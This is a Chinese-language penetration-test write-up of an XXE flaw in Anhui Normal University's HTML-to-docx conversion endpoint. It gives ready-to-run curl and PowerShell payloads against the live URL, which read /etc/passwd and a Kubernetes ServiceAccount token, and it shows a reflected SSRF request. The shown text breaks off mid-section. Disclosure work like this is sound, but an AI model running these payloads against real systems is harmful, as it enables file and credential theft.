@@ -1,0 +1,503 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="description" content="一次授权渗透测试记录：教务系统 HTML 转 docx 接口因 docx4j 解析未加固存在 XXE，可读取容器内任意文本文件，并完整读取 production 命名空间的 ServiceAccount 凭据。">
+<title>安徽师范大学教务系统 XXE 漏洞分析：HTML 转 docx 接口导致 K8s 集群凭据泄露 · AHNUweber 的博客</title>
+
+
+<link rel="icon" href="/img/favicon.svg">
+
+
+<!-- 主题样式（苏联工业风） -->
+<link rel="stylesheet" href="/css/style.css">
+
+
+
+<meta name="generator" content="Hexo 7.3.0"></head>
+<body class="layout-post">
+  <header class="site-header">
+  <div class="header-inner">
+    <a class="brand" href="/">
+      <!-- 构成主义几何徽章：红方块 + 黑三角 + 黄铜条 -->
+      <span class="brand-mark" aria-hidden="true">
+        <span class="bm-block"></span>
+        <span class="bm-tri"></span>
+        <span class="bm-bar"></span>
+      </span>
+      <span class="brand-text">
+        <strong>AHNUweber 的博客</strong>
+        <em>渗透测试和一些ctf的知识</em>
+      </span>
+    </a>
+
+    <button class="nav-toggle" id="nav-toggle" aria-label="切换菜单">
+      <span></span><span></span><span></span>
+    </button>
+
+    <nav class="site-nav" id="site-nav">
+      
+        
+          <a class="nav-link" href="/">首页</a>
+        
+          <a class="nav-link" href="/archives/">归档</a>
+        
+          <a class="nav-link" href="/categories/">分类</a>
+        
+          <a class="nav-link" href="/tags/">标签</a>
+        
+          <a class="nav-link" href="/about/">关于</a>
+        
+      
+      <div class="search-box">
+        <input type="search" id="search-input" placeholder="检索站内文章…" autocomplete="off">
+        <div class="search-result" id="search-result"></div>
+      </div>
+    </nav>
+  </div>
+  <div class="header-rule" aria-hidden="true"></div>
+</header>
+
+
+  <main class="site-main">
+    <article class="post-detail">
+  <header class="post-head">
+    <div class="post-head-rule"></div>
+    <h1 class="post-title">安徽师范大学教务系统 XXE 漏洞分析：HTML 转 docx 接口导致 K8s 集群凭据泄露</h1>
+    <div class="post-meta">
+      <span class="meta-item">发布于 2026-12-02</span>
+      
+        <span class="meta-item">更新于 2026-12-02</span>
+      
+      
+        <span class="meta-item">
+          分类：
+          
+            <a href="/categories/%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90/">漏洞分析</a>
+          
+        </span>
+      
+    </div>
+    
+      <div class="post-tags">
+        
+          <a class="tag" href="/tags/XXE/">#XXE</a>
+        
+          <a class="tag" href="/tags/SSRF/">#SSRF</a>
+        
+          <a class="tag" href="/tags/%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E8%AF%BB%E5%8F%96/">#任意文件读取</a>
+        
+          <a class="tag" href="/tags/Kubernetes/">#Kubernetes</a>
+        
+          <a class="tag" href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/">#渗透测试</a>
+        
+      </div>
+    
+  </header>
+
+  
+
+  <div class="post-content">
+    <p>2026 年 10 月，我在对安徽师范大学综合教务系统（<code>jw.ahnu.edu.cn</code>）进行授权测试时，发现其学生端的「HTML 转 docx」文档转换接口存在 <strong>XXE 外部实体注入</strong>（CWE-611）。</p>
+<span id="more"></span>
+
+<p>该漏洞同时具备<strong>任意文件读取</strong>与<strong>可回显 SSRF</strong> 双重属性：攻击者（任一登录学生即可）在转换接口的 <code>html</code> 字段中注入外部实体，就能读取服务器进程可访问的任意文本文件，并把内容回显到返回的 docx 正文里。顺着这条读取通道，我完整拿到了容器内 Kubernetes ServiceAccount 的三件套——<code>token</code>、<code>namespace</code>、<code>ca.crt</code>——等价于一份可用的 kubeconfig 凭据材料，构成生产集群凭据泄露。</p>
+<p>本文记录漏洞的发现与完整验证过程、成因分析及修复建议，文中账号、Cookie、Token 等敏感信息均已脱敏。</p>
+<h2 id="一、漏洞基本信息"><a href="#一、漏洞基本信息" class="headerlink" title="一、漏洞基本信息"></a>一、漏洞基本信息</h2><table>
+<thead>
+<tr>
+<th>项目</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>漏洞名称</td>
+<td>安徽师范大学教务系统 HTML 转 docx 转换接口存在 XXE 漏洞导致 Kubernetes 生产集群凭据泄露</td>
+</tr>
+<tr>
+<td>漏洞类型</td>
+<td>XXE 外部实体注入（CWE-611）、任意文件读取、可回显 SSRF（CWE-918）</td>
+</tr>
+<tr>
+<td>危害等级</td>
+<td>严重</td>
+</tr>
+<tr>
+<td>CVSS 3.1 评分</td>
+<td>9.3（严重）；按仅已验证影响的保守口径为 7.4（高危）</td>
+</tr>
+<tr>
+<td>漏洞 URL</td>
+<td><code>https://jw.ahnu.edu.cn/student/utils/msoffice/html-to-docx/convert</code></td>
+</tr>
+<tr>
+<td>影响范围</td>
+<td>安徽师范大学综合教务系统全体用户；Kubernetes <code>production</code> 命名空间及集群凭据</td>
+</tr>
+<tr>
+<td>发现方式</td>
+<td>授权渗透测试 + 渗透测试 Agent 辅助探路</td>
+</tr>
+<tr>
+<td>验证环境</td>
+<td>校内&#x2F;外部网络环境，curl、Burp Suite、PowerShell、Python3</td>
+</tr>
+<tr>
+<td>触发前提</td>
+<td>任一已登录用户（普通学生账号即可，测试使用本人账号）</td>
+</tr>
+<tr>
+<td>发现时间</td>
+<td>2026-10-15</td>
+</tr>
+</tbody></table>
+<h2 id="二、漏洞描述与原理"><a href="#二、漏洞描述与原理" class="headerlink" title="二、漏洞描述与原理"></a>二、漏洞描述与原理</h2><h3 id="2-1-目标接口"><a href="#2-1-目标接口" class="headerlink" title="2.1 目标接口"></a>2.1 目标接口</h3><p>教务系统学生端的文档转换接口位于：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">POST https://jw.ahnu.edu.cn/student/utils/msoffice/html-to-docx/convert</span><br></pre></td></tr></table></figure>
+
+<p>请求以表单方式提交一个名为 <code>param</code> 的字段，其值为 JSON 字符串，包含 <code>title</code>、<code>html</code>、<code>pageOption</code> 等字段。后端使用 <strong>docx4j</strong> 的 <code>XHTMLImporterImpl</code> 把 <code>html</code> 字段中的内容转换为 Word 文档（OOXML），然后以 <code>application/vnd.openxmlformats-officedocument.wordprocessingml.document</code> 类型返回：</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/student/utils/msoffice/html-to-docx/convert</span> <span class="meta">HTTP/1.1</span></span><br><span class="line"><span class="attribute">Host</span><span class="punctuation">: </span>jw.ahnu.edu.cn</span><br><span class="line"><span class="attribute">Content-Type</span><span class="punctuation">: </span>application/x-www-form-urlencoded</span><br><span class="line"><span class="attribute">Cookie</span><span class="punctuation">: </span>SESSION=***; __pstsid__=***; __pidxid__=***</span><br><span class="line"></span><br><span class="line"><span class="language-xml">param=&#123;&quot;title&quot;:&quot;T&quot;,&quot;html&quot;:&quot;<span class="tag">&lt;<span class="name">html</span>&gt;</span><span class="tag">&lt;<span class="name">body</span>&gt;</span><span class="tag">&lt;<span class="name">p</span>&gt;</span>hello<span class="tag">&lt;/<span class="name">p</span>&gt;</span><span class="tag">&lt;/<span class="name">body</span>&gt;</span><span class="tag">&lt;/<span class="name">html</span>&gt;</span>&quot;&#125;</span></span><br></pre></td></tr></table></figure>
+
+<h3 id="2-2-成因：XML-解析器未加固"><a href="#2-2-成因：XML-解析器未加固" class="headerlink" title="2.2 成因：XML 解析器未加固"></a>2.2 成因：XML 解析器未加固</h3><p>docx4j 的 <code>XHTMLImporterImpl</code> 在转换时需要先把用户提交的 HTML 当作 XML 解析，底层使用 Xerces&#x2F;JAXP。<strong>Xerces&#x2F;JAXP 默认允许 DTD 与外部实体</strong>，而应用没有做任何安全加固——既没有开启 <code>FEATURE_SECURE_PROCESSING</code>，也没有设置 <code>disallow-doctype-decl=true</code>、<code>external-general-entities=false</code>。</p>
+<p>于是攻击者可以在 <code>html</code> 中注入完整的 XML 声明与 DOCTYPE 外部实体：</p>
+<figure class="highlight xml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?xml version=<span class="string">&quot;1.0&quot;</span>?&gt;</span></span><br><span class="line"><span class="meta">&lt;!DOCTYPE r [<span class="meta">&lt;!ENTITY x <span class="keyword">SYSTEM</span> <span class="string">&quot;file:///etc/passwd&quot;</span>&gt;</span>]&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">html</span>&gt;</span><span class="tag">&lt;<span class="name">body</span>&gt;</span><span class="tag">&lt;<span class="name">p</span>&gt;</span><span class="symbol">&amp;x;</span><span class="tag">&lt;/<span class="name">p</span>&gt;</span><span class="tag">&lt;/<span class="name">body</span>&gt;</span><span class="tag">&lt;/<span class="name">html</span>&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>docx4j 解析这段 XML 时会展开实体 <code>&amp;x;</code>，把 <code>file:///etc/passwd</code> 的内容写进生成的 docx 段落。这一原语有两种利用面：</p>
+<ul>
+<li><code>SYSTEM &quot;file://...&quot;</code>：读取服务器进程可访问的任意文本文件；</li>
+<li><code>SYSTEM &quot;http(s)://...&quot;</code>：让后端发起 HTTP 请求，并把响应体回显出来（可回显 SSRF）。</li>
+</ul>
+<h3 id="2-3-为什么影响到了-Kubernetes"><a href="#2-3-为什么影响到了-Kubernetes" class="headerlink" title="2.3 为什么影响到了 Kubernetes"></a>2.3 为什么影响到了 Kubernetes</h3><p>转换服务以 Java 应用（容器内用户 <code>java-app</code>）的形式运行在 Kubernetes Pod 中。默认情况下，Kubernetes 会把 ServiceAccount 凭据自动挂载到容器内：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">/var/run/secrets/kubernetes.io/serviceaccount/</span><br><span class="line">├── token       # ServiceAccount 的 JWT Token</span><br><span class="line">├── namespace   # 当前命名空间</span><br><span class="line">└── ca.crt      # 集群根 CA 证书</span><br></pre></td></tr></table></figure>
+
+<p><code>token</code> + <code>namespace</code> + <code>ca.crt</code> 三者组合，就是一份可以直接构造 <code>kubeconfig</code> 的完整凭据材料。本次读到的 Token 是 <strong>908 字符的 RS256 JWT，不含 <code>exp</code> 声明</strong>，属于 legacy 型永久有效 Token（<code>default-token-x92vm</code>）——不会自动过期、不会自动轮换，泄露后长期可用。</p>
+<h2 id="三、漏洞验证过程"><a href="#三、漏洞验证过程" class="headerlink" title="三、漏洞验证过程"></a>三、漏洞验证过程</h2><blockquote>
+<p>本次验证基于授权测试，全程只读：未写入、删除、修改任何数据与配置；未使用窃取的 Token 调用 Kubernetes API；未下载任何业务数据；云元数据等越界目标主动放弃验证。</p>
+</blockquote>
+<h3 id="步骤一：登录并获取会话凭据"><a href="#步骤一：登录并获取会话凭据" class="headerlink" title="步骤一：登录并获取会话凭据"></a>步骤一：登录并获取会话凭据</h3><p>以本人账号登录教务系统后，按 F12 打开开发者工具，在「应用 → Cookie &#x2F; 本地存储」中可以找到 <code>SESSION</code>、<code>__pstsid__</code>、<code>__pidxid__</code> 等会话凭据。后续请求转换接口时，需要携带这些凭据。</p>
+<figure>
+<img src="/2026/12/02/%E5%AE%89%E5%BE%BD%E5%B8%88%E8%8C%83%E5%A4%A7%E5%AD%A6%E6%95%99%E5%8A%A1%E7%B3%BB%E7%BB%9FXXE%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90/step1.png" class="">
+<figcaption>图 1　登录教务系统后，在 F12 中查看接口所需的会话凭据（已脱敏）</figcaption>
+</figure>
+
+<h3 id="步骤二：构造-XXE-Payload-并触发"><a href="#步骤二：构造-XXE-Payload-并触发" class="headerlink" title="步骤二：构造 XXE Payload 并触发"></a>步骤二：构造 XXE Payload 并触发</h3><p>先构造 JSON 请求体，再用 <code>curl</code> 提交。注意 JSON 字符串里的双引号需要转义：</p>
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span><span class="attr">&quot;title&quot;</span><span class="punctuation">:</span><span class="string">&quot;T&quot;</span><span class="punctuation">,</span><span class="attr">&quot;html&quot;</span><span class="punctuation">:</span><span class="string">&quot;&lt;?xml version=\&quot;1.0\&quot;?&gt;&lt;!DOCTYPE r [&lt;!ENTITY x SYSTEM \&quot;file:///etc/passwd\&quot;&gt;]&gt;&lt;html&gt;&lt;body&gt;&lt;p&gt;&amp;x;&lt;/p&gt;&lt;/body&gt;&lt;/html&gt;&quot;</span><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
+
+<p>本地用 PowerShell 生成请求体并发送：</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$html</span> = <span class="string">&#x27;&lt;?xml version=&quot;1.0&quot;?&gt;&lt;!DOCTYPE r [&lt;!ENTITY x SYSTEM &quot;file:///etc/passwd&quot;&gt;]&gt;&lt;html&gt;&lt;body&gt;&lt;p&gt;&amp;x;&lt;/p&gt;&lt;/body&gt;&lt;/html&gt;&#x27;</span></span><br><span class="line"><span class="variable">$body</span> = <span class="string">&#x27;&#123;&quot;title&quot;:&quot;T&quot;,&quot;html&quot;:&quot;&#x27;</span> + <span class="variable">$html</span>.Replace(<span class="string">&#x27;&quot;&#x27;</span>,<span class="string">&#x27;\&quot;&#x27;</span>) + <span class="string">&#x27;&quot;&#125;&#x27;</span></span><br><span class="line"><span class="built_in">Set-Content</span> <span class="literal">-Path</span> payload.txt <span class="literal">-Value</span> <span class="variable">$body</span> <span class="literal">-Encoding</span> ascii <span class="literal">-NoNewline</span></span><br><span class="line"></span><br><span class="line">curl.exe <span class="literal">-sk</span> <span class="literal">-b</span> <span class="string">&quot;SESSION=***; __pstsid__=***; __pidxid__=***&quot;</span> `</span><br><span class="line">  <span class="literal">-X</span> POST <span class="literal">-H</span> <span class="string">&quot;Content-Type: application/x-www-form-urlencoded&quot;</span> `</span><br><span class="line">  <span class="literal">--data-urlencode</span> <span class="string">&quot;param@payload.txt&quot;</span> <span class="literal">-o</span> xxe_passwd.docx `</span><br><span class="line">  <span class="literal">-w</span> <span class="string">&quot;code=%&#123;http_code&#125; len=%&#123;size_download&#125; ct=%&#123;content_type&#125;\n&quot;</span> `</span><br><span class="line">  <span class="string">&quot;https://jw.ahnu.edu.cn/student/utils/msoffice/html-to-docx/convert&quot;</span></span><br></pre></td></tr></table></figure>
+
+<p>响应 <code>code=200</code>，并正常返回了一个 docx 文件，说明恶意 XML 声明已被后端接受并处理：</p>
+<figure>
+<img src="/2026/12/02/%E5%AE%89%E5%BE%BD%E5%B8%88%E8%8C%83%E5%A4%A7%E5%AD%A6%E6%95%99%E5%8A%A1%E7%B3%BB%E7%BB%9FXXE%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90/step2.png" class="">
+<figcaption>图 2　提交 XXE Payload 后接口返回 200，响应体为 docx</figcaption>
+</figure>
+
+<h3 id="步骤三：解压-docx，确认任意文件读取"><a href="#步骤三：解压-docx，确认任意文件读取" class="headerlink" title="步骤三：解压 docx，确认任意文件读取"></a>步骤三：解压 docx，确认任意文件读取</h3><p>docx 本质上是 zip 包，解压后读取 <code>word/document.xml</code> 即可看到转换后的正文。用 PowerShell 直接读取：</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">Add-Type</span> <span class="literal">-AssemblyName</span> System.IO.Compression.FileSystem</span><br><span class="line"><span class="variable">$zip</span> = [<span class="type">System.IO.Compression.ZipFile</span>]::OpenRead(<span class="string">&quot;<span class="variable">$PWD</span>\xxe_passwd.docx&quot;</span>)</span><br><span class="line"><span class="variable">$entry</span> = <span class="variable">$zip</span>.Entries | <span class="built_in">Where-Object</span> &#123; <span class="variable">$_</span>.FullName <span class="operator">-eq</span> <span class="string">&quot;word/document.xml&quot;</span> &#125;</span><br><span class="line"><span class="variable">$reader</span> = <span class="built_in">New-Object</span> System.IO.StreamReader(<span class="variable">$entry</span>.Open())</span><br><span class="line"><span class="variable">$content</span> = <span class="variable">$reader</span>.ReadToEnd()</span><br><span class="line"><span class="variable">$reader</span>.Close()</span><br><span class="line"><span class="variable">$zip</span>.Dispose()</span><br><span class="line"><span class="built_in">Write-Host</span> <span class="variable">$content</span></span><br></pre></td></tr></table></figure>
+
+<p><code>word/document.xml</code> 中出现了 <code>/etc/passwd</code> 的内容（<code>root:x:0:0:root:/root:/bin/bash</code> 等），证明 <code>file://</code> 协议生效、XXE 漏洞真实存在：</p>
+<figure>
+<img src="/2026/12/02/%E5%AE%89%E5%BE%BD%E5%B8%88%E8%8C%83%E5%A4%A7%E5%AD%A6%E6%95%99%E5%8A%A1%E7%B3%BB%E7%BB%9FXXE%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90/step3.png" class="">
+<figcaption>图 3　解压返回的 docx，word/document.xml 中包含 /etc/passwd 内容</figcaption>
+</figure>
+
+<h3 id="步骤四：AI-Agent-辅助的容器与集群信息收集"><a href="#步骤四：AI-Agent-辅助的容器与集群信息收集" class="headerlink" title="步骤四：AI Agent 辅助的容器与集群信息收集"></a>步骤四：AI Agent 辅助的容器与集群信息收集</h3><p>确认文件读取原语后，我借助 AI Agent 对容器环境做了受控的探路（仅读取常见信息文件，未做任何写入）。得到以下信息：</p>
+<p><strong>系统信息：</strong></p>
+<table>
+<thead>
+<tr>
+<th>文件</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>/etc/passwd</code></td>
+<td>20 个用户名（含 <code>java-app</code>）</td>
+</tr>
+<tr>
+<td><code>/etc/hostname</code></td>
+<td><code>web-student-f54676b45-fjk8j</code>（Pod 名）</td>
+</tr>
+<tr>
+<td><code>/etc/hosts</code></td>
+<td><code>127.0.0.1 localhost</code>、<code>10.233.93.113 web-student-...</code></td>
+</tr>
+<tr>
+<td><code>/etc/issue</code></td>
+<td>Debian GNU&#x2F;Linux 10</td>
+</tr>
+<tr>
+<td><code>/etc/resolv.conf</code></td>
+<td><code>nameserver 169.254.25.10</code>；<code>search production.svc.cluster.local svc.cluster.local cluster.local eams.supwisdom.com</code></td>
+</tr>
+<tr>
+<td><code>/etc/group</code></td>
+<td><code>java-app:x:1000:</code>（无特权组）</td>
+</tr>
+<tr>
+<td><code>/etc/os-release</code></td>
+<td>Debian GNU&#x2F;Linux 10 (buster)</td>
+</tr>
+<tr>
+<td><code>/etc/debian_version</code></td>
+<td>10.5</td>
+</tr>
+<tr>
+<td><code>/etc/timezone</code></td>
+<td>Asia&#x2F;Shanghai</td>
+</tr>
+<tr>
+<td><code>/etc/nsswitch.conf</code></td>
+<td><code>passwd: files</code>、<code>group: files</code>、<code>hosts: files dns</code></td>
+</tr>
+<tr>
+<td><code>/etc/host.conf</code></td>
+<td>multi on</td>
+</tr>
+<tr>
+<td><code>/etc/shells</code></td>
+<td><code>/bin/sh</code>、<code>/bin/bash</code>、<code>/bin/rbash</code>、<code>/bin/dash</code></td>
+</tr>
+<tr>
+<td><code>/etc/fstab</code></td>
+<td><code># UNCONFIGURED FSTAB FOR BASE SYSTEM</code></td>
+</tr>
+<tr>
+<td><code>/etc/environment</code></td>
+<td>空</td>
+</tr>
+</tbody></table>
+<p>从 <code>resolv.conf</code> 的 <code>production.svc.cluster.local</code> 搜索域和 <code>/etc/hosts</code> 的 Pod 名可以确认：目标运行在 Kubernetes 的 <code>production</code> 命名空间中。</p>
+<p><strong>Kubernetes 凭据文件：</strong></p>
+<table>
+<thead>
+<tr>
+<th>文件</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>namespace</code></td>
+<td><code>production</code></td>
+</tr>
+<tr>
+<td><code>token</code></td>
+<td>908 字符 JWT</td>
+</tr>
+<tr>
+<td><code>ca.crt</code></td>
+<td>K8s 集群 CA（CN&#x3D;kubernetes，2020-09-02 → 2030-08-31）</td>
+</tr>
+</tbody></table>
+<p><strong>权限边界（读不到的文件）：</strong></p>
+<table>
+<thead>
+<tr>
+<th>文件</th>
+<th>结果</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>/etc/shadow</code></td>
+<td>Permission denied</td>
+<td>容器权限配置正确</td>
+</tr>
+<tr>
+<td><code>/app/application.yml</code></td>
+<td>FileNotFoundException</td>
+<td>在 jar 包里</td>
+</tr>
+<tr>
+<td><code>/app/application.properties</code></td>
+<td>FileNotFoundException</td>
+<td>在 jar 包里</td>
+</tr>
+<tr>
+<td><code>/home/java-app/application.yml</code></td>
+<td>FileNotFoundException</td>
+<td>不存在</td>
+</tr>
+<tr>
+<td>其他 13 个配置路径</td>
+<td>FileNotFoundException</td>
+<td>全部不存在</td>
+</tr>
+<tr>
+<td><code>.bash_history</code>、<code>.bashrc</code>、<code>.profile</code></td>
+<td>FileNotFoundException</td>
+<td>不存在</td>
+</tr>
+<tr>
+<td><code>.ssh/id_rsa</code></td>
+<td>FileNotFoundException</td>
+<td>不存在</td>
+</tr>
+<tr>
+<td><code>/proc/1/environ</code></td>
+<td>SAXParseException</td>
+<td>内容含 NUL</td>
+</tr>
+<tr>
+<td><code>/proc/1/maps</code></td>
+<td>IOException: Invalid argument</td>
+<td><code>/proc</code> 虚拟文件系统</td>
+</tr>
+<tr>
+<td><code>/proc/net/tcp</code></td>
+<td>IOException: Invalid argument</td>
+<td><code>/proc</code> 虚拟文件系统</td>
+</tr>
+</tbody></table>
+<p>对读取到的 JWT 做离线解析：Header 为 RS256，Payload 中 <code>sub</code> 为 <code>system:serviceaccount:production:default</code>，且<strong>没有 <code>exp</code> 字段</strong>，即该 Token 永久有效。这也解释了为什么本次泄露被定为「严重」：凭据本身不会过期，而集群 CA 与命名空间也一并泄露。</p>
+<h3 id="步骤五：读取-ServiceAccount-Token"><a href="#步骤五：读取-ServiceAccount-Token" class="headerlink" title="步骤五：读取 ServiceAccount Token"></a>步骤五：读取 ServiceAccount Token</h3><p>思路与步骤二完全一致，只把外部实体的目标换成 ServiceAccount 的挂载目录：</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$html</span> = <span class="string">&#x27;&lt;?xml version=&quot;1.0&quot;?&gt;&lt;!DOCTYPE r [&lt;!ENTITY x SYSTEM &quot;file:///var/run/secrets/kubernetes.io/serviceaccount/token&quot;&gt;]&gt;&lt;html&gt;&lt;body&gt;&lt;p&gt;&amp;x;&lt;/p&gt;&lt;/body&gt;&lt;/html&gt;&#x27;</span></span><br><span class="line"><span class="variable">$body</span> = <span class="string">&#x27;&#123;&quot;title&quot;:&quot;T&quot;,&quot;html&quot;:&quot;&#x27;</span> + <span class="variable">$html</span>.Replace(<span class="string">&#x27;&quot;&#x27;</span>,<span class="string">&#x27;\&quot;&#x27;</span>) + <span class="string">&#x27;&quot;&#125;&#x27;</span></span><br><span class="line"><span class="built_in">Set-Content</span> <span class="literal">-Path</span> payload.txt <span class="literal">-Value</span> <span class="variable">$body</span> <span class="literal">-Encoding</span> ascii <span class="literal">-NoNewline</span></span><br><span class="line"></span><br><span class="line">curl.exe <span class="literal">-sk</span> <span class="literal">-b</span> <span class="string">&quot;SESSION=***; __pstsid__=***; __pidxid__=***&quot;</span> `</span><br><span class="line">  <span class="literal">-X</span> POST <span class="literal">-H</span> <span class="string">&quot;Content-Type: application/x-www-form-urlencoded&quot;</span> `</span><br><span class="line">  <span class="literal">--data-urlencode</span> <span class="string">&quot;param@payload.txt&quot;</span> <span class="literal">-o</span> token_resp.docx `</span><br><span class="line">  <span class="literal">-w</span> <span class="string">&quot;code=%&#123;http_code&#125; len=%&#123;size_download&#125;\n&quot;</span> `</span><br><span class="line">  <span class="string">&quot;https://jw.ahnu.edu.cn/student/utils/msoffice/html-to-docx/convert&quot;</span></span><br></pre></td></tr></table></figure>
+
+<p>接口返回 <code>code=200</code>、<code>len=5592</code>。接着从 <code>word/document.xml</code> 中把 <code>&lt;w:t&gt;</code> 节点里的文本拼回来，即可还原出 Token：</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$texts</span> = [<span class="type">regex</span>]::Matches(<span class="variable">$content</span>, <span class="string">&#x27;(?s)&lt;w:t[^&gt;]*&gt;(.*?)&lt;/w:t&gt;&#x27;</span>) | <span class="built_in">ForEach-Object</span> &#123; <span class="variable">$_</span>.Groups[<span class="number">1</span>].Value &#125;</span><br><span class="line"><span class="variable">$token</span> = (<span class="variable">$texts</span> <span class="operator">-join</span> <span class="string">&quot;&quot;</span>).Trim()</span><br><span class="line"><span class="built_in">Write-Host</span> <span class="variable">$token</span></span><br></pre></td></tr></table></figure>
+
+<p>拿到的 Token 形如（已截断脱敏）：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">eyJhbGciOiJSUzI1NiIsImtpZCI6...（共 908 字符，RS256，无 exp）</span><br></pre></td></tr></table></figure>
+
+<figure>
+<img src="/2026/12/02/%E5%AE%89%E5%BE%BD%E5%B8%88%E8%8C%83%E5%A4%A7%E5%AD%A6%E6%95%99%E5%8A%A1%E7%B3%BB%E7%BB%9FXXE%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90/step4.png" class="">
+<figcaption>图 4　通过 XXE 读取 /var/run/secrets/kubernetes.io/serviceaccount/token 并还原 JWT</figcaption>
+</figure>
+
+<p>它是 K8s 集群 <code>production</code> 命名空间下 <code>default</code> ServiceAccount 的登录凭证。拿到它，就等于以 <code>system:serviceaccount:production:default</code> 的身份向 K8s API Server 证明自己：</p>
+<ul>
+<li><strong>身份</strong>：<code>system:serviceaccount:production:default</code></li>
+<li><strong>有效期</strong>：无 <code>exp</code>，永久有效（legacy <code>default-token-x92vm</code> 方式）</li>
+<li><strong>配套材料</strong>：<code>ca.crt</code>（集群根 CA）与 <code>namespace</code>（命名空间）</li>
+<li><strong>可构造产物</strong>：一份指向生产集群的 <code>kubeconfig</code></li>
+</ul>
+<p>需要说明的是，<code>default</code> SA 在 K8s 中如果没有被显式绑定 Role，默认权限近乎为空，所以「当前能直接做多少」取决于它的 RBAC 绑定。读权限探测这类操作预计会造成日志告警，遵守测试边界，我没有做进一步验证。</p>
+<h3 id="步骤六：可回显-SSRF-验证"><a href="#步骤六：可回显-SSRF-验证" class="headerlink" title="步骤六：可回显 SSRF 验证"></a>步骤六：可回显 SSRF 验证</h3><p>XXE 的外部实体同样支持 <code>http(s)://</code> 协议。把实体指向一个可返回内容的 URL：</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$html</span> = <span class="string">&#x27;&lt;?xml version=&quot;1.0&quot;?&gt;&lt;!DOCTYPE r [&lt;!ENTITY x SYSTEM &quot;https://jw.ahnu.edu.cn/cas/serviceValidate?service=x&amp;ticket=x&quot;&gt;]&gt;&lt;html&gt;&lt;body&gt;&lt;p&gt;&amp;x;&lt;/p&gt;&lt;/body&gt;&lt;/html&gt;&#x27;</span></span><br><span class="line"><span class="variable">$body</span> = <span class="string">&#x27;&#123;&quot;title&quot;:&quot;T&quot;,&quot;html&quot;:&quot;&#x27;</span> + <span class="variable">$html</span>.Replace(<span class="string">&#x27;&quot;&#x27;</span>,<span class="string">&#x27;\&quot;&#x27;</span>) + <span class="string">&#x27;&quot;&#125;&#x27;</span></span><br><span class="line"><span class="built_in">Set-Content</span> <span class="literal">-Path</span> payload.txt <span class="literal">-Value</span> <span class="variable">$body</span> <span class="literal">-Encoding</span> ascii <span class="literal">-NoNewline</span></span><br><span class="line"></span><br><span class="line">curl.exe <span class="literal">-sk</span> <span class="literal">-b</span> <span class="string">&quot;SESSION=***; __pstsid__=***; __pidxid__=***&quot;</span> `</span><br><span class="line">  <span class="literal">-X</span> POST <span class="literal">-H</span> <span class="string">&quot;Content-Type: application/x-www-form-urlencoded&quot;</span> `</span><br><span class="line">  <span class="literal">--data-urlencode</span> <span class="string">&quot;param@payload.txt&quot;</span> <span class="literal">-o</span> ssrf_cas.docx `</span><br><span class="line">  <span class="literal">-w</span> <span class="string">&quot;code=%&#123;http_code&#125; len=%&#123;size_download&#125;\n&quot;</span> `</span><br><span class="line">  <span class="string">&quot;https://jw.ahnu.edu.cn/student/utils/msoffice/html-to-docx/convert&quot;</span></span><br></pre></td></tr></table></figure>
+
+<p>接口返回 <code>code=200</code>、<code>len=5019</code>，解压后 <code>word/document.xml</code> 中出现了 CAS 的响应内容 <code>&lt;w:t&gt;Ticket &#39;x&#39; not recognized&lt;/w:t&gt;</code>：</p>
+<figure>
